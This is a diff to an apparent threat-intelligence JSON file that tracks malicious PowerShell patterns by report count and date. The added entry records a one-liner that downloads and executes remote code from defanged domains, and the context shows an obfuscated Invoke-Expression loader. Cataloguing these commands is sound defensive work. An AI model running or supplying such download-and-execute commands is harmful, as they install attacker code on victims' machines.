@@ -1281,6 +1281,19 @@
     ]
   },
   {
+    "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
+    "LastSeen": "2026-12-12T09:53:37.989000+00:00",
+    "ReportIds": [
+      "cmxk8m35c079g0oml37l900v8"
+    ],
+    "PayloadExamples": [
+      "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
+    ]
+  },
+  {
     "Pattern": "powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb.com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
